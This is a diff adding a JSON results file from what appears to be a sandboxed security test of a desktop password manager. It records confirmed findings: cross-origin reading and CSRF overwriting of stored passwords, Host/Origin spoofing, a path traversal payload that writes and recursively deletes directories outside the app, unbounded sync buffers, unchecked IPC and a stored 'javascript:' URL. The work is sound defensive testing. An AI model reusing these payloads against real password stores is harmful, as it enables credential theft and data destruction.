@@ -1,0 +1,399 @@
+{
+  "sandbox": "D:\\programdata\\尼玛管理器开发空间\\PC验收\\tmp\\sec-sandbox-1798212471580",
+  "results": [
+    {
+      "id": "SEC-01",
+      "title": "恶意网页跨源读取全部密码（CORS *）+ 简单 POST 跨站写入/篡改密码",
+      "severity": "严重/Critical",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "真实浏览器实测：跨源读取明文密码成功=true；text/plain 免预检 POST 插入条目成功=true（落库=true）；text/plain batch overwrite 篡改原密码成功=true",
+      "data": {
+        "browserKind": "真实 Microsoft Edge (headless, 独立 D 盘 profile)",
+        "evilOrigin": "http://127.0.0.1:56206",
+        "apiBase": "http://127.0.0.1:38470",
+        "browserOut": {
+          "listVaults": {
+            "status": 200,
+            "body": {
+              "ok": true,
+              "data": [
+                {
+                  "id": "vault_71d75791-c02c-4a27-b516-69ae346b5830",
+                  "name": "安全PoC密码库",
+                  "color": "linear-gradient(150deg,#5aa0ff,#2f6bff 58%,#5b4bff)",
+                  "createdAt": 1798212472314,
+                  "updatedAt": 1798212472336
+                }
+              ]
+            }
+          },
+          "exportVault": {
+            "status": 200,
+            "body": {
+              "ok": true,
+              "data": {
+                "format": "squirrel-vault-export",
+                "version": 3,
+                "exportedAt": 1798212472787,
+                "vault": {
+                  "id": "vault_71d75791-c02c-4a27-b516-69ae346b5830",
+                  "name": "安全PoC密码库",
+                  "color": "linear-gradient(150deg,#5aa0ff,#2f6bff 58%,#5b4bff)"
+                },
+                "categories": [
+                  {
+                    "id": "cat_786f9900-473e-48da-8cea-4b406b506635",
+                    "name": "网银",
+                    "sortOrder": 1,
+                    "createdAt": 1798212472321,
+                    "updatedAt": 1798212472321,
+                    "deletedAt": null
+                  }
+                ],
+                "entries": [
+                  {
+                    "id": "ent_3c764212-ee12-45f6-a700-459326139cd1",
+                    "categoryId": "cat_786f9900-473e-48da-8cea-4b406b506635",
+                    "title": "银行主账号",
+                    "account": "victim_bank_001",
+                    "url": "https://bank.example.com",
+                    "password": "SENTINEL_BANK_PASSWORD_8888",
+                    "secondaryPassword": null,
+                    "note": "",
+                    "createdAt": 1798212472330,
+                    "updatedAt": 1798212472330,
+                    "deletedAt": null,
+                    "currentVersionId": "ver_8f0c7b37-d358-440c-b3ca-fbf1c4351eaf"
+                  }
+                ],
+                "versions": {
+                  "ent_3c764212-ee12-45f6-a700-459326139cd1": [
+                    {
+                      "id": "ver_8f0c7b37-d358-440c-b3ca-fbf1c4351eaf",
+                      "entryId": "ent_3c764212-ee12-45f6-a700-459326139cd1",
+                      "seq": 1,
+                      "prevId": null,
+                      "nextId": null,
+                      "createdAt": 1798212472330,
+                      "source": "create",
+                      "changedFields": [],
+                      "snapshot": {
+                        "title": "银行主账号",
+                        "account": "victim_bank_001",
+                        "url": "https://bank.example.com",
+                        "password": "SENTINEL_BANK_PASSWORD_8888",
+                        "secondaryPassword": null,
+                        "note": ""
+                      }
+                    }
+                  ]
+                }
+              }
+            }
+          },
+          "csrfPostEntry": {
+            "status": 200,
+            "body": {
+              "ok": true,
+              "data": {
+                "id": "ent_da20cf38-eaa7-4e10-9b2c-64ff2688b2d1",
+                "categoryId": "cat_786f9900-473e-48da-8cea-4b406b506635",
+                "title": "CSRF恶意网页插入条目",
+                "account": "csrf_evil",
+                "url": "",
+                "password": "CSRF_PLANTED_PW",
+                "secondaryPassword": null,
+                "note": "",
+                "createdAt": 1798212472791,
+                "updatedAt": 1798212472791,
+                "deletedAt": null,
+                "currentVersionId": "ver_446d4ec7-54c4-4487-b0f4-9bca2f038799"
+              }
+            }
+          },
+          "csrfBatchOverwrite": {
+            "status": 200,
+            "body": {
+              "ok": true,
+              "data": [
+                {
+                  "index": 0,
+                  "status": "updated",
+                  "id": "ent_3c764212-ee12-45f6-a700-459326139cd1",
+                  "title": "银行主账号"
+                }
+              ]
+            }
+          }
+        },
+        "csrfInsertedExists": true,
+        "bankPasswordAfterBrowserAttack": "CSRF_OVERWRITTEN_BANK_PASSWORD"
+      },
+      "time": "2026-12-25T15:27:56.338Z"
+    },
+    {
+      "id": "SEC-01b",
+      "title": "HTTP 服务不校验 Origin/Host 且对任意 Origin 返回 ACAO:*",
+      "severity": "高/High",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "Host=evil-attacker.com 返回 200；Origin=https://evil-attacker.com 返回 Access-Control-Allow-Origin=*；OPTIONS 预检返回 204",
+      "data": {
+        "hostSpoofStatus": 200,
+        "originAco": "*",
+        "optionsStatus": 204,
+        "optionsHeaders": {
+          "access-control-allow-origin": "*",
+          "access-control-allow-methods": "GET,POST,PATCH,DELETE,OPTIONS",
+          "access-control-allow-headers": "Content-Type",
+          "date": "Fri, 25 Dec 2026 15:27:56 GMT",
+          "connection": "keep-alive",
+          "keep-alive": "timeout=5"
+        }
+      },
+      "time": "2026-12-25T15:27:56.387Z"
+    },
+    {
+      "id": "SEC-03a",
+      "title": "POST 不存在索引的 vaultId/categories 直接在磁盘建库目录（无 getVaultMeta 校验）",
+      "severity": "高/High",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "不存在的 vault_orphan_nonindex_82354 调 createCategory 返回 200，磁盘写入 true，但 vaults.json 索引里不存在（UI 不可见的孤儿数据/任意路径写文件前置条件）",
+      "data": {
+        "status": 200,
+        "body": {
+          "ok": true,
+          "data": {
+            "id": "cat_cbf9dfb9-353b-421f-b463-7d4425fa5061",
+            "name": "孤儿分类",
+            "sortOrder": 1,
+            "createdAt": 1798212476389,
+            "updatedAt": 1798212476389,
+            "deletedAt": null
+          }
+        },
+        "orphanFileWritten": true,
+        "inIndex": false
+      },
+      "time": "2026-12-25T15:27:56.392Z"
+    },
+    {
+      "id": "SEC-03b",
+      "title": "HTTP API vaultId 双重编码/先切后解码路径穿越，在 userDataDir 外写任意目录与 vault.json",
+      "severity": "严重/Critical",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "仅调用 HTTP POST .../categories（传 ..%5C..%5Chttp_escape_target，无需同步、无需索引、无需口令），在 userDataDir 之外写出了 vault.json=true，HTTP 状态=200",
+      "data": {
+        "rawUrlSegment": "..%5C..%5Chttp_escape_target",
+        "decodedVaultId": "..\\..\\http_escape_target",
+        "httpStatus": 200,
+        "body": {
+          "ok": true,
+          "data": {
+            "id": "cat_85a77b22-b8e5-4cfe-a387-92443a51965f",
+            "name": "路径穿越写入分类",
+            "sortOrder": 1,
+            "createdAt": 1798212476394,
+            "updatedAt": 1798212476394,
+            "deletedAt": null
+          }
+        },
+        "targetOutsideUserData": true,
+        "targetInsideSandbox": true,
+        "vaultJsonWritten": true,
+        "containsInjectedCategory": true,
+        "escapedDirFileList": [
+          "vault.json"
+        ]
+      },
+      "time": "2026-12-25T15:27:56.399Z"
+    },
+    {
+      "id": "SEC-04",
+      "title": "完整远程攻击链：未配对 TCP vault 绕过配对确认写入 + ../ vault.id 污染索引 + HTTP DELETE 递归删除外部目录",
+      "severity": "严重/Critical",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "未点接受配对（phase=incoming 直接变为 done）就返回 ok=true，把 ../../ 形式的 id 写进 vaults.json=true，随后 HTTP DELETE 该 id 返回 200 并把 userDataDir 外的靶目录连同 canary 文件递归删除（目录已消失=true）",
+      "data": {
+        "phaseBeforePayload": "incoming",
+        "phaseAfterPayload": "done",
+        "resultMsg": {
+          "type": "result",
+          "ok": true,
+          "summary": {
+            "added": 0,
+            "updated": 0,
+            "categories": 0
+          }
+        },
+        "poisonedInIndex": true,
+        "plantedInVictimDir": true,
+        "victimDirPathRelativeToStore": "..\\important_victim_dir",
+        "canaryExistedBeforeDelete": true,
+        "httpDeleteStatus": 200,
+        "httpDeleteBody": {
+          "ok": true,
+          "data": {
+            "deleted": true
+          }
+        },
+        "victimDirExistsAfterDelete": false,
+        "canaryExistsAfterDelete": false,
+        "pairingModalScreenshot": "D:\\programdata\\尼玛管理器开发空间\\PC验收\\evidence\\screenshots\\sec04-unpaired-import-while-pairing-prompt.jpg",
+        "allActionsStayedInsideSandbox": true
+      },
+      "time": "2026-12-25T15:27:57.097Z"
+    },
+    {
+      "id": "SEC-05",
+      "title": "同步 TCP 未认证连接无换行无限累积 buffer（无最大帧长限制，可耗尽主进程内存）",
+      "severity": "高/High",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "未发 hello 未发换行仅连接后发送 32MB 字符串，服务端未关闭连接也未报错拒绝（连接仍开=true），主进程 RSS 从 142.0MB 增至 322.8MB；对比 HTTP API 有 5MB 上限而 sync TCP sess.buffer 无上限",
+      "data": {
+        "sentMegabytesWithoutNewline": 32,
+        "socketStillOpenNotRejectedByServer": true,
+        "rssBeforeMB": 142,
+        "rssAfterMB": 322.8,
+        "heapUsedDeltaMB": 157.3,
+        "contrastHttpApiLimitMB": 5
+      },
+      "time": "2026-12-25T15:28:01.188Z"
+    },
+    {
+      "id": "SEC-07",
+      "title": "自定义协议 nima-video:// 无路径白名单且 supportFetchAPI+bypassCSP，可读任意本地文件",
+      "severity": "高/High",
+      "confirmed": false,
+      "exploitWorked": false,
+      "note": "渲染进程直接 fetch nima-video://local/?path=任意路径：读取保险库外私有哨兵文件成功=false，读取系统 win.ini 成功=false（只读无害系统配置，未触碰任何私人文件）",
+      "data": {
+        "videoFetchRes": [
+          {
+            "requestedPath": "D:\\programdata\\尼玛管理器开发空间\\PC验收\\tmp\\sec-sandbox-1798212471580\\private_canary_outside_vault.txt",
+            "error": "TypeError: Failed to fetch"
+          },
+          {
+            "requestedPath": "C:\\Windows\\win.ini",
+            "error": "TypeError: Failed to fetch"
+          }
+        ]
+      },
+      "time": "2026-12-25T15:28:01.194Z"
+    },
+    {
+      "id": "SEC-08",
+      "title": "IPC handler 不校验 event.senderFrame URL（data: 页面可调用全部密码 IPC）且 settings 非 string 类型可写入（可导致门禁死锁）",
+      "severity": "高/High",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "从 data:text/html 来源的独立页面调用 ipcRenderer.invoke('vaults:list') 成功返回 1 个库；调用 settings:save 传 entryPassword=12345(数字) 被原样写入=true（前端 gate 用 === 比较字符串会永远无法匹配 → 锁死进不去库）",
+      "data": {
+        "ipcProbe": {
+          "url": "data:text/html;charset=utf-8,%3Chtml%3E%3Cbody%3Euntrusted%20origin%3C%2Fbody%3E%3C%2Fhtml%3E",
+          "listCount": 1,
+          "badSettings": {
+            "background": "aurora",
+            "videoPath": {
+              "not": "string"
+            },
+            "entryPassword": 12345,
+            "autoStart": false,
+            "extraUnknownKey": "kept?"
+          }
+        },
+        "restoredOk": true
+      },
+      "time": "2026-12-25T15:28:01.310Z"
+    },
+    {
+      "id": "SEC-09",
+      "title": "分类 sortOrder 与库 color 缺 zod 校验可写入任意类型字符串（破坏排序比较器）",
+      "severity": "中/Medium",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "PATCH sortOrder=\"not-a-number\" 返回 200 并落库（当前 sortOrder=\"not-a-number\"），前端 sort(a,b=>a.sortOrder-b.sortOrder) 产生 NaN",
+      "data": {
+        "badSortStatus": 200,
+        "storedSortOrder": "not-a-number",
+        "badColorStatus": 200,
+        "badColorAccepted": "url(https://evil.example/track.png)"
+      },
+      "time": "2026-12-25T15:28:01.337Z"
+    },
+    {
+      "id": "SEC-10",
+      "title": "vault.json 局部截断损坏后，一次普通写入把空 fallback 覆盖回磁盘导致全部原有密码丢失",
+      "severity": "严重/Critical（数据丢失）",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "截断 vault.json 制造损坏后，仅一次 POST categories 写入（HTTP 200），原文件里 6 个密码项全被覆盖成空数组（覆盖后 entries=0），而磁盘 backups/ 里明明有 1 份含 ≥5 条的完好快照却从未被用于恢复或提示！",
+      "data": {
+        "originalSizeBytes": 2942,
+        "corruptThenWriteHttpStatus": 200,
+        "entriesInOverwrittenFile": 0,
+        "categoriesInOverwrittenFile": [
+          "新分类后写入"
+        ],
+        "originalEntryTitleStillPresent": false,
+        "intactBackupsAvailableOnDisk": 1,
+        "backupsAutoUsedForRecovery": false
+      },
+      "time": "2026-12-25T15:28:01.495Z"
+    },
+    {
+      "id": "SEC-06a",
+      "title": "同步合并绕过 normalizeUrl 把 javascript: URL 写入数据库（但 window.open 层 setWindowOpenHandler 拦截执行）",
+      "severity": "高/High",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "经正常配对导入后数据库 entry.url 原样存为 javascript:window.__pwned_from_sync=1（绕过 service.normalizeUrl）；点击打开时 pwned=0、openExternal 调用=[]（渲染层 setWindowOpenHandler 协议白名单挡住了执行，说明防线在最后一环，但脏数据已落盘且链接 href 本身危险）",
+      "data": {
+        "storedUrlInDb": "javascript:window.__pwned_from_sync=1",
+        "pwnedAfterClick": 0,
+        "openExternalCalls": []
+      },
+      "time": "2026-12-25T15:28:04.433Z"
+    },
+    {
+      "id": "SEC-06b",
+      "title": "同步包 entry.title 传对象未经 zod 校验直接 merge 落盘，打开库导致 React 渲染崩溃白屏且重启后持久复现（持久化 DoS）",
+      "severity": "高/High",
+      "confirmed": true,
+      "exploitWorked": true,
+      "note": "导入接口返回 ok=true 接收了对象类型 title；点进该库后 root 文本长度=0（白屏/树卸载），报 pageerror=e.title.slice is not a function；刷新渲染进程重进仍 rootTextLen=0（脏数据已落 vault.json 持久破坏 UI）",
+      "data": {
+        "importResult": {
+          "type": "result",
+          "ok": true,
+          "summary": {
+            "added": 1,
+            "updated": 0,
+            "categories": 1
+          }
+        },
+        "afterOpenState": {
+          "rootChildCount": 0,
+          "rootTextLen": 0,
+          "bodyTextSample": "",
+          "hasVaultBody": false
+        },
+        "afterReloadState": {
+          "rootChildCount": 0,
+          "rootTextLen": 0,
+          "hasVaultBody": false
+        },
+        "pageErrorsSample": [
+          "e.title.slice is not a function"
+        ],
+        "crashScreenshot": "D:\\programdata\\尼玛管理器开发空间\\PC验收\\evidence\\screenshots\\sec06-react-crash-white-screen.jpg"
+      },
+      "time": "2026-12-25T15:28:16.452Z"
+    }
+  ]
+}
